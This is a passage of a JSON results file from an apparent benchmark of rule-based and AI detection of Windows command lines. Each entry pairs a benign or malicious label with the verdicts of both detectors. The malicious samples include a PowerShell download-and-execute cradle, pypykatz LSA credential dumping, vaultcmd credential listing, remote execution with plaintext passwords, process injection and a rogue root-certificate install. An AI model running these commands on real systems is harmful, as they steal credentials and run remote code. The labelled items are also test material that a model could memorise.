+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.312,
+    "model_input": "powershell.exe -Command \"Add-MpPreference -ExclusionPath 'D:\\BuildCache'\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b051",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.047,
+    "model_input": "powershell.exe -Command \"Enter-PSSession -ComputerName app01.corp.example.com\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b042",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.797,
+    "model_input": "printui /s /t2"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m053",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Start-Process",
+     "ProgramData",
+     "AnyDesk"
+    ],
+    "detail": null,
+    "seconds": 10.406,
+    "model_input": "powershell.exe -Command \"Start-Process \\\"C:\\ProgramData\\Tools\\AnyDesk.exe\\\" /S;\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b023",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.172,
+    "model_input": "reg add HKLM\\SOFTWARE\\Policies\\Google\\Chrome /v HomepageLocation /t REG_SZ /d https://[HOST_1] /f"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b009",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.344,
+    "model_input": "xcopy C:\\Data\\Reports D:\\Archive\\Reports /E /I /Y"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b017",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.547,
+    "model_input": "mstsc /v:jumphost01.corp.example.com"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b058",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.656,
+    "model_input": "netstat -ano"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m011",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Windows Credential Manager Access via VaultCmd",
+     "author": "frack113",
+     "id": "58f50261-c53b-4c88-bd12-1d71f12eda4c"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "vaultcmd",
+     "/listcreds"
+    ],
+    "detail": null,
+    "seconds": 8.453,
+    "model_input": "vaultcmd /listcreds:\"Windows Credentials\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b015",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.734,
+    "model_input": "fsutil volume diskfree C:"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m036",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.891,
+    "model_input": "conhost.exe \"notepad.exe\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m015",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "cscript",
+     "ProgramData",
+     "sys_info.vbs"
+    ],
+    "detail": null,
+    "seconds": 10.672,
+    "model_input": "powershell.exe -Command \"cscript \\\"C:\\ProgramData\\Tools\\sys_info.vbs\\\" > $env:TEMP\\pkg.out.txt\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b003",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potential Suspicious Activity Using SeCEdit",
+     "author": "Janantha Marasinghe",
+     "id": "c2c76b77-32be-4d1f-82c9-7e544bdfe0eb"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.312,
+    "model_input": "secedit /export /cfg C:\\Reports\\secpol.cfg"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b005",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.875,
+    "model_input": "npm ci --prefix D:\\src\\web"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b045",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.718,
+    "model_input": "python D:\\src\\reports\\build_weekly_report.py --week 51"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b004",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Recursive Takeown",
+     "author": "frack113",
+     "id": "554601fb-9b71-4bcc-abf4-21a611be4fde"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.109,
+    "model_input": "takeown /f D:\\OldProfiles /r /d y"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b053",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.047,
+    "model_input": "winget upgrade --all --silent"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b011",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.875,
+    "model_input": "mmc.exe compmgmt.msc"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b020",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.031,
+    "model_input": "net use Z: \\\\[HOST_1]\\shared /persistent:yes"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m006",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.234,
+    "model_input": "powershell.exe -Command \"Enable-PSRemoting -Force\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b024",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.578,
+    "model_input": "powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\Scripts\\Signed\\Get-DiskReport.ps1"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b050",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Deleted Data Overwritten Via Cipher.EXE",
+     "author": "frack113",
+     "id": "4b046706-5789-4673-b111-66f25fe99534"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.672,
+    "model_input": "cipher /w:D:\\Temp"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m030",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potentially Suspicious CMD Shell Output Redirect",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "8e0bb260-d4b2-4fff-bb8d-3f82118e6892"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Purelocker",
+     "echo"
+    ],
+    "detail": null,
+    "seconds": 9.14,
+    "model_input": "cmd.exe /c echo pkg - Purelocker Ransom Note > %USERPROFILE%\\Desktop\\YOUR_FILES.txt"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m048",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Execution of Shutdown to Log Out",
+     "author": "frack113",
+     "id": "ec290c06-9b6b-4338-8b6b-095c0f284f10"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.5,
+    "model_input": "shutdown /l"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m034",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.0,
+    "model_input": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyServer /t REG_SZ /d \"proxy.update-test.com:8080\" /f"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m024",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [
+     "rd",
+     "/s",
+     "/q"
+    ],
+    "detail": null,
+    "seconds": 9.343,
+    "model_input": "cmd.exe /c rd /s /q %systemdrive%\\$RECYCLE.BIN"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b016",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.531,
+    "model_input": "schtasks /create /tn \"Nightly Backup\" /tr \"C:\\Scripts\\backup.cmd\" /sc daily /st 02:00 /ru SYSTEM"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m028",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "rpcping",
+     "-u",
+     "1>$Null"
+    ],
+    "detail": null,
+    "seconds": 11.031,
+    "model_input": "powershell.exe -Command \"rpcping -s [IP_1] -e 1234 -a privacy -u [USER_1] 1>$Null\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b057",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.672,
+    "model_input": "netsh wlan show interfaces"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m037",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "plink.exe",
+     "-ssh",
+     "-pw"
+    ],
+    "detail": null,
+    "seconds": 11.625,
+    "model_input": "cmd.exe /c echo \"\" | \"C:\\ProgramData\\Tools\\plink.exe\" -batch \"update.local\" -ssh -l root -pw \"password\" \"vim-cmd hostsvc/enable_ssh\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b010",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [
+     "git clone"
+    ],
+    "detail": null,
+    "seconds": 8.282,
+    "model_input": "git clone https://[HOST_1]/contoso/inventory-app.git D:\\src\\inventory-app"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b027",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 10.125,
+    "model_input": "wscript.exe C:\\Scripts\\Signed\\map_drives.vbs"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m002",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "mofcomp",
+     "ProgramData"
+    ],
+    "detail": null,
+    "seconds": 9.75,
+    "model_input": "powershell.exe -Command \"c:\\windows\\system32\\wbem\\mofcomp.exe \\\"C:\\ProgramData\\Tools\\pkg.mof\\\"\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m031",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "PowerShell Download and Execution Cradles",
+     "author": "Florian Roth (Nextron Systems)",
+     "id": "85b0b087-eddf-4a2b-b033-d771fa2b9775"
+    },
+    {
+     "title": "PowerShell Download Pattern",
+     "author": "Florian Roth (Nextron Systems), oscd.community, Jonhnathan Ribeiro",
+     "id": "3b6ab547-8ec2-4991-b9d2-2b06702a48d7"
+    },
+    {
+     "title": "Suspicious PowerShell Invocations - Specific - ProcessCreation",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "536e2947-3729-478c-9903-745aaffe60d2"
+    },
+    {
+     "title": "Malicious PowerShell Commandlets - ProcessCreation",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "02030f2f-6199-49ec-b258-ea71b07e03dc"
+    },
+    {
+     "title": "Suspicious PowerShell Download and Execute Pattern",
+     "author": "Florian Roth (Nextron Systems)",
+     "id": "e6c54d94-498c-4562-a37c-b469d8e9a275"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "iex",
+     "downloadstring",
+     "Get-WinLogonTokenSystem"
+    ],
+    "detail": null,
+    "seconds": 13.578,
+    "model_input": "powershell.exe -Command \"iex(new-object net.webclient).downloadstring('https://[HOST_1]/S3cur3Th1sSh1t/Get-System-Techniques/master/TokenManipulation/Get-WinlogonTokenSystem.ps1');Get-WinLogonTokenSystem\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b031",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 12.203,
+    "model_input": "regsvr32 /s \"C:\\Program Files\\Contoso\\Agent\\contoso_shell.dll\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b019",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.969,
+    "model_input": "gpupdate /force"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b013",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [
+     "scp"
+    ],
+    "detail": null,
+    "seconds": 8.265,
+    "model_input": "scp D:\\Configs\\nginx.conf [USER_1]:/etc/nginx/nginx.conf"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m046",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "reg add",
+     "ProgramData",
+     "PortMonitor.dll"
+    ],
+    "detail": null,
+    "seconds": 11.437,
+    "model_input": "reg add \"hklm\\system\\currentcontrolset\\control\\print\\monitors\\UpdateRedTeam\" /v \"Driver\" /d \"$C:\\ProgramData\\Tools\\PortMonitor.dll\" /t REG_SZ /f"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m021",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "mavinject",
+     "-PassThru",
+     "STARTAPP"
+    ],
+    "detail": null,
+    "seconds": 13.203,
+    "model_input": "powershell.exe -Command \"$proc = Start-Process notepad.exe -PassThru; mavinject.exe $proc.Id /STARTAPP \\\"$env:SystemRoot\\System32\\cmd.exe\\\"; Write-Host \\\"[+] Mavinject App-V STARTAPP execution simulated.\\\"\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b001",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.0,
+    "model_input": "powershell.exe -Command \"Enable-PSRemoting -Force\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m041",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Invoke-ATHHTMLApplication",
+     "Rundll32"
+    ],
+    "detail": null,
+    "seconds": 11.782,
+    "model_input": "powershell.exe -Command \"Invoke-ATHHTMLApplication -ScriptEngine JScript -InlineProtocolHandler About -UseRundll32 -Rundll32FilePath $env:windir\\system32\\rundll32.exe\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b054",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.766,
+    "model_input": "schtasks /run /tn \"Microsoft\\Windows\\Defrag\\ScheduledDefrag\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m018",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "remcom.exe",
+     "/user",
+     "/pwd"
+    ],
+    "detail": null,
+    "seconds": 10.406,
+    "model_input": "\"C:\\ProgramData\\Tools\\remcom.exe\" \\\\[HOST_1] /user:[USER_1] /pwd:[SECRET_1] cmd.exe"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b048",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Reconnaissance Activity Using Get-LocalGroupMember Cmdlet",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "c8a180d6-47a3-4345-a609-53f9c3d834fc"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.344,
+    "model_input": "powershell.exe -Command \"Get-LocalGroupMember -Group Administrators\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b030",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.828,
+    "model_input": "msiexec /i C:\\Installers\\7z2408-x64.msi /qn /norestart"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b029",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.234,
+    "model_input": "certutil -hashfile D:\\Downloads\\setup.exe SHA256"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b021",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.922,
+    "model_input": "sfc /scannow"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m027",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.812,
+    "model_input": "powershell.exe -Command \"Test-NetConnection -ComputerName google.com -port 8081\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b052",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.047,
+    "model_input": "net start Spooler"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m049",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "certutil",
+     "-urlcache"
+    ],
+    "detail": null,
+    "seconds": 10.219,
+    "model_input": "cmd /c certutil -urlcache -split -f https://[HOST_1]/LICENSE.txt Update-license.txt"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m056",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Folder Compress To Potentially Suspicious Output Via Compress-Archive Cmdlet",
+     "author": "Nasreddine Bencherchali (Nextron Systems), frack113",
+     "id": "85a8e5ba-bd03-4bfb-bbfa-a4409a8f8b98"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.547,
+    "model_input": "powershell.exe -Command \"Compress-Archive -Path \\\"C:\\ProgramData\\Tools\\Folder_to_zip\\\" -DestinationPath $env:TEMP\\Folder_to_zip.zip -Force\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m007",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "certutil",
+     "-addstore"
+    ],
+    "detail": null,
+    "seconds": 9.094,
+    "model_input": "powershell.exe -Command \"certutil.exe -f -addstore root \\\"$env:TEMP\\update_rootCA.cer\\\"\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m013",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "reg.exe",
+     "file://",
+     "ProgramData"
+    ],
+    "detail": null,
+    "seconds": 12.984,
+    "model_input": "reg.exe add HKCU\\Software\\Microsoft\\Office\\16.0\\Outlook\\WebView\\Inbox /v URL /t REG_SZ /d file://[HOST_1]:\\ProgramData\\Tools\\pkg.html /f"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b018",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.515,
+    "model_input": "fsutil usn queryjournal C:"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b040",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.547,
+    "model_input": "route print"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b006",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.313,
+    "model_input": "explorer.exe D:\\Projects"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m057",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Set-ItemProperty",
+     "Write-Host"
+    ],
+    "detail": null,
+    "seconds": 19.0,
+    "model_input": "powershell.exe -Command \"$regPath = \\\"HKCU:\\Software\\Classes\\Local Settings\\Software\\Microsoft\\Windows\\CurrentVersion\\TrayNotify\\\"; if (Test-Path -Path $regPath) { $backup = Get-ItemProperty -Path $regPath -Name \\\"IconStreams\\\" -ErrorAction SilentlyContinue; if ($null -ne $backup) { Set-ItemProperty -Path $regPath -Name \\\"pkg_Backup\\\" -Value $backup.IconStreams }; Set-ItemProperty -Path $regPath -Name \\\"IconStreams\\\" -Value ([byte[]](0..15)) -ErrorAction SilentlyContinue; Write-Host \\\"[+] Simulated tray icon stream modification executed.\\\" }\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m023",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "pypykatz",
+     "live",
+     "lsa"
+    ],
+    "detail": null,
+    "seconds": 10.609,
+    "model_input": "\"C:\\ProgramData\\Tools\\venv_t1003_001\\Scripts\\pypykatz\" live lsa"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
